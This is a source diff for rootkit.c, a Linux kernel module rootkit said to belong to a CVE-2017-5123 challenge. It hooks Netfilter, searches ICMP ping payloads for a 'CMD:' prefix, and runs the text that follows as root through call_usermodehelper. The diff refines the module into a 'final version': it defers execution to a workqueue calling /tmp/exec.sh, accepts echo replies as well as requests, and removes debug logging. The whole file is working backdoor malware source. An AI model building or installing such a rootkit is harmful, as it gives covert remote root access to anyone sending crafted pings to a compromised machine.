@@ -1,9 +1,9 @@
 /*
- * rootkit.c - Loadable Kernel Module (LKM) Rootkit
+ * rootkit.c - Loadable Kernel Module (LKM) Rootkit (Final Version)
  * 
  * Uses a Netfilter hook to intercept incoming ICMP (ping) packets.
  * If the ping data field contains "CMD:<command>", the command is
- * executed as root using call_usermodehelper().
+ * executed as root using call_usermodehelper() via a workqueue.
  *
  * Part of CVE-2017-5123 challenge - for educational purposes only.
  */
@@ -16,15 +16,49 @@
 #include <linux/icmp.h>
 #include <linux/skbuff.h>
 #include <linux/init.h>
+#include <linux/workqueue.h>
+#include <linux/slab.h>
 
 MODULE_LICENSE("GPL");
-MODULE_AUTHOR("Yahya");
+MODULE_AUTHOR("Student");
 MODULE_DESCRIPTION("ICMP Rootkit - Educational purposes only");
 
 #define MAGIC_CMD "CMD:"
 #define MAGIC_LEN 4
 
 static struct nf_hook_ops icmp_hook_ops;
+
+/* ============================================================
+ * WORKQUEUE STRUCTURE
+ * We use a workqueue to defer command execution from the
+ * network hook (softirq context) to a safe process context.
+ * This prevents the kernel from freezing/deadlocking.
+ * ============================================================ */
+
+struct cmd_work {
+    struct work_struct work;
+    char command[256];
+};
+
+/* This function runs in process context via the workqueue */
+static void exec_cmd(struct work_struct *work)
+{
+    struct cmd_work *cmd = container_of(work, struct cmd_work, work);
+
+    char *argv[] = {"/tmp/exec.sh", cmd->command, NULL};
+    char *envp[] = {"HOME=/", "PATH=/sbin:/bin:/usr/sbin:/usr/bin", NULL};
+
+    printk(KERN_INFO "rootkit: executing command: %s\n", cmd->command);
+    call_usermodehelper(argv[0], argv, envp, UMH_WAIT_PROC);
+
+    kfree(cmd);
+}
+
+/* ============================================================
+ * NETFILTER HOOK FUNCTION
+ * Intercepts all incoming packets and checks for ICMP pings
+ * containing our magic "CMD:" prefix in the data field.
+ * ============================================================ */
 
 static unsigned int icmp_hook(void *priv,
                               struct sk_buff *skb,
@@ -34,105 +68,79 @@ static unsigned int icmp_hook(void *priv,
     struct icmphdr *icmp_header;
     unsigned char *data;
     int data_len;
-    char command[256];
     int i;
-
-    /* Debug: hook is being called */
-    printk(KERN_INFO "rootkit: hook called!\n");
 
     ip_header = ip_hdr(skb);
     if (!ip_header)
         return NF_ACCEPT;
 
-    /* Debug: print protocol number */
-    printk(KERN_INFO "rootkit: protocol=%d\n", ip_header->protocol);
-
-    /* Check if ICMP (protocol 1) */
+    /* Only process ICMP packets */
     if (ip_header->protocol != IPPROTO_ICMP)
         return NF_ACCEPT;
 
-    printk(KERN_INFO "rootkit: is ICMP!\n");
-
-    /* Make sure we can access the full packet data in contiguous memory */
+    /* Linearize packet data into contiguous memory */
     if (skb_linearize(skb) < 0)
         return NF_ACCEPT;
 
-    /* Re-get headers after linearize (pointers may have changed) */
+    /* Re-get headers after linearize */
     ip_header = ip_hdr(skb);
     icmp_header = (struct icmphdr *)((unsigned char *)ip_header + ip_header->ihl * 4);
 
     if (!icmp_header)
         return NF_ACCEPT;
 
-    /* Debug: print ICMP type */
-    printk(KERN_INFO "rootkit: icmp type=%d\n", icmp_header->type);
-
-    /* Check if Echo Request (type 8) */
-    if (icmp_header->type != ICMP_ECHO)
+    /* Accept both Echo Request (8) and Echo Reply (0) */
+    if (icmp_header->type != ICMP_ECHO && icmp_header->type != ICMP_ECHOREPLY)
         return NF_ACCEPT;
-
-    printk(KERN_INFO "rootkit: is ECHO request!\n");
 
     /* Get data after ICMP header */
     data = (unsigned char *)icmp_header + sizeof(struct icmphdr);
     data_len = ntohs(ip_header->tot_len) - ip_header->ihl * 4 - sizeof(struct icmphdr);
 
-    /* Debug: print data length */
-    printk(KERN_INFO "rootkit: data_len=%d\n", data_len);
-
-    if (data_len <= 0)
+    if (data_len <= MAGIC_LEN)
         return NF_ACCEPT;
 
-    /* Debug: print first 16 bytes of data as hex */
-    printk(KERN_INFO "rootkit: first bytes: %02x %02x %02x %02x %02x %02x %02x %02x\n",
-           data[0], data[1], data[2], data[3],
-           data[4], data[5], data[6], data[7]);
-
-    /* The ping -p option repeats the pattern to fill the data field.
-     * The first 8 bytes may be a timestamp, then our pattern starts.
-     * We search through ALL the data for our magic string "CMD:" */
-
+    /* Search for "CMD:" anywhere in the data */
     for (i = 0; i < data_len - MAGIC_LEN; i++) {
         if (memcmp(data + i, MAGIC_CMD, MAGIC_LEN) == 0) {
-            /* Found CMD: at position i */
+            /* Found CMD: — extract and execute the command */
+            struct cmd_work *cmd;
             int cmd_len;
+            int j;
 
-            printk(KERN_INFO "rootkit: CMD found at offset %d!\n", i);
-
-            cmd_len = data_len - i - MAGIC_LEN;
-            if (cmd_len <= 0 || cmd_len >= (int)sizeof(command) - 1)
+            cmd = kmalloc(sizeof(struct cmd_work), GFP_ATOMIC);
+            if (!cmd)
                 return NF_ACCEPT;
 
-            memcpy(command, data + i + MAGIC_LEN, cmd_len);
-            command[cmd_len] = '\0';
+            cmd_len = data_len - i - MAGIC_LEN;
+            if (cmd_len >= (int)sizeof(cmd->command))
+                cmd_len = sizeof(cmd->command) - 1;
 
-            /* Remove any trailing garbage or non-printable padding */
-            for (cmd_len = cmd_len - 1; cmd_len >= 0; cmd_len--) {
-                if (command[cmd_len] == '\0' ||
-                    command[cmd_len] < 0x20 ||
-                    command[cmd_len] > 0x7e) {
-                    command[cmd_len] = '\0';
-                } else {
+            memcpy(cmd->command, data + i + MAGIC_LEN, cmd_len);
+            cmd->command[cmd_len] = '\0';
+
+            /* Remove trailing non-printable characters */
+            for (j = cmd_len - 1; j >= 0; j--) {
+                if (cmd->command[j] < 0x20 || cmd->command[j] > 0x7e)
+                    cmd->command[j] = '\0';
+                else
                     break;
-                }
             }
 
-            printk(KERN_INFO "rootkit: executing command: %s\n", command);
-
-            /* Execute command as root using call_usermodehelper */
-            {
-                char *argv[] = {"/bin/sh", "-c", command, NULL};
-                char *envp[] = {"HOME=/", "PATH=/sbin:/bin:/usr/sbin:/usr/bin", NULL};
-                call_usermodehelper(argv[0], argv, envp, UMH_WAIT_EXEC);
-            }
+            /* Schedule command execution in process context */
+            INIT_WORK(&cmd->work, exec_cmd);
+            schedule_work(&cmd->work);
 
             return NF_ACCEPT;
         }
     }
 
-    printk(KERN_INFO "rootkit: no CMD found in data\n");
     return NF_ACCEPT;
 }
+
+/* ============================================================
+ * MODULE INIT - Called on: sudo insmod rootkit.ko
+ * ============================================================ */
 
 static int __init rootkit_init(void)
 {
@@ -145,6 +153,10 @@ static int __init rootkit_init(void)
     printk(KERN_INFO "rootkit: module loaded, ICMP hook active\n");
     return 0;
 }
+
+/* ============================================================
+ * MODULE EXIT - Called on: sudo rmmod rootkit
+ * ============================================================ */
 
 static void __exit rootkit_exit(void)
 {
